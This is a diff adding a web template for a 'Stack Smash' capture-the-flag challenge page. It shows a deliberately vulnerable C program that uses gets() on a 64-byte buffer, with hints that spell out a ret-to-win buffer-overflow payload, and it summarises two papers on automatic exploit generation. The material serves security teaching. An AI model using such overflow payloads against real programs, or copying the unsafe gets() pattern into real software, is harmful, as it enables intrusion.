@@ -1,0 +1,144 @@
+{% extends "base.html" %}
+{% block title %}Stack Smash — Binary Exploitation (Hard){% endblock %}
+{% block head %}
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/xterm@5.3.0/css/xterm.min.css"/>
+<style>
+  #terminal-wrap{background:#000;border:2px solid #30363d;border-radius:6px;padding:4px}
+</style>
+{% endblock %}
+{% block content %}
+<div class="ch-page">
+  <div class="ch-header">
+    <span class="badge badge-hard">Hard</span>
+    <span class="cat-tag">Binary Exploitation</span>
+    {% if solved %}<span class="solved-tag">&#x2713; Solved</span>{% endif %}
+  </div>
+  <h2>Stack Smash</h2>
+
+  <div class="story">
+    <p>
+      Classic buffer overflow. The program reads input with <code>gets()</code> into a
+      64-byte buffer. There is a <code>win()</code> function that prints the flag —
+      it is never called normally. Overflow the buffer to overwrite the return address
+      and redirect execution to <code>win()</code>.
+    </p>
+  </div>
+
+  <div class="info-box">
+    <strong>Vulnerable snippet:</strong>
+    <pre>void win() { puts("CTF{...}"); }
+
+void vuln() {
+    char buf[64];
+    gets(buf);    // &lt;-- overflow here
+}
+int main() {
+    printf("win() is at: %p\n", win);  // address given!
+    vuln();
+}</pre>
+    <p>The binary is compiled with <code>-no-pie -fno-stack-protector</code>.
+       The address of <code>win()</code> is printed on startup.</p>
+  </div>
+
+  <button class="btn" id="connect-btn" onclick="connectTerminal()">Connect Terminal</button>
+  <div id="terminal-wrap"><div id="terminal"></div></div>
+
+  {% if flag %}
+  <div class="flag-box" style="margin-top:1rem">
+    <strong>&#x1F3C1; Flag:</strong> <code>{{ flag }}</code>
+  </div>
+  <div class="intel-box">
+    <div class="intel-header">&#x1F4E1; INTEL RECOVERED — Operation Shadow: Complete</div>
+    <p>Stack overwritten. Execution redirected. Final system compromised.</p>
+    <pre>OPERATION SHADOW — BREACH RECONSTRUCTION COMPLETE.
+
+  Session Hijacking  &#x2713;  Cookie Monster     &#x2713;  JWT Jailbreak
+  Cryptography       &#x2713;  Wiener's Gambit    &#x2713;  Tiny Exponent
+  Steganography      &#x2713;  Hidden in Plain    &#x2713;  Double Concealment
+  AI & ML Security   &#x2713;  SecureBot          &#x2713;  WAF Whisperer
+  Binary Exploit     &#x2713;  Printf Pandora     &#x2713;  Stack Smash
+
+All 10 vulnerabilities traced. The Shadow Operative's
+full attack chain has been reconstructed and documented.</pre>
+    <p>You have completed the CTF. Well done.</p>
+  </div>
+  {% elif error %}
+  <div class="error-box" style="margin-top:1rem">{{ error }}</div>
+  {% endif %}
+
+  <form method="POST" style="margin-top:1rem">
+    <label>Submit flag from terminal:</label>
+    <input type="text" name="answer" placeholder="CTF{...}" style="width:100%;font-family:monospace" />
+    <button type="submit" class="btn">Submit Flag</button>
+  </form>
+
+  <details class="hint-box" style="margin-top:1rem">
+    <summary>Hint</summary>
+    <p>Buffer is 64 bytes. On x86-64 you typically need 64 + 8 (saved RBP) = 72 bytes of padding before the return address.</p>
+    <p>Python payload: <code>python3 -c "import sys,struct; sys.stdout.buffer.write(b'A'*72 + struct.pack('&lt;Q', 0xADDRESS))"</code></p>
+    <p>In the terminal: pipe the output of that command as input using shell substitution or pwntools.</p>
+  </details>
+
+  <details class="hint-box" style="margin-top:1rem">
+    <summary>Stack Layout &amp; Offset Calculation</summary>
+    <pre style="background:#161b22;padding:.6rem;border-radius:4px;line-height:1.6">x86-64 stack frame (grows downward):
+
+  High address
+  ┌─────────────────────────┐
+  │  return address (8 B)   │  &larr; overwrite with win()
+  ├─────────────────────────┤
+  │  saved RBP      (8 B)   │
+  ├─────────────────────────┤
+  │  buf[64]        (64 B)  │  &larr; input starts here
+  └─────────────────────────┘
+  Low address
+
+  Padding needed = sizeof(buf) + sizeof(saved RBP)
+                 = 64 + 8
+                 = <strong>72 bytes</strong>
+
+  Payload = b'A' * 72 + pack('&lt;Q', win_addr)</pre>
+  </details>
+
+  <details class="hint-box" style="margin-top:1rem">
+    <summary>Research Background — Paper 1</summary>
+    <p>
+      <strong>PwnMaster: Automatic Buffer Overflow and Format String Vulnerability Detection and Exploitation</strong><br/>
+      Florin Petrean et al. &mdash;
+      <em>IEEE Conference Publication, 2024</em><br/>
+      <a href="https://ieeexplore.ieee.org/document/10554220/" target="_blank" rel="noopener">&#x1F517; Full Paper</a>
+    </p>
+    <p>
+      PwnMaster automatically identifies <code>gets(buf)</code> as one of the
+      most exploitable patterns in C code and generates ret-to-win payloads via
+      symbolic execution &mdash; the same attack path this challenge requires,
+      confirming these vulnerabilities are exploitable at scale beyond CTFs.
+    </p>
+  </details>
+
+  <details class="hint-box" style="margin-top:1rem">
+    <summary>Research Background — Paper 2</summary>
+    <p>
+      <strong>PBAEG: Combine-Vulnerabilities AEG to Defeat Protection Mechanisms</strong><br/>
+      Multiple authors &mdash;
+      <em>Cybersecurity, Springer Nature, 2024</em><br/>
+      <a href="https://link.springer.com/article/10.1186/s42400-024-00322-9" target="_blank" rel="noopener">&#x1F517; Full Paper</a>
+    </p>
+    <p>
+      PBAEG's two-stage exploit methodology starts with an address leak
+      (simulated here by printing <code>win()</code>'s address at runtime)
+      then constructs a precise overflow payload to redirect execution &mdash;
+      the exact approach needed to solve this challenge, and a real technique
+      used to defeat ASLR and stack canaries in hardened production binaries.
+    </p>
+  </details>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/xterm@5.3.0/lib/xterm.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/xterm-addon-fit@0.8.0/lib/xterm-addon-fit.min.js"></script>
+<script src="/static/js/socket.io.min.js"></script>
+<script src="{{ url_for('static', filename='js/terminal.js') }}"></script>
+<script>
+  initTerminal("binary2");
+</script>
+{% endblock %}
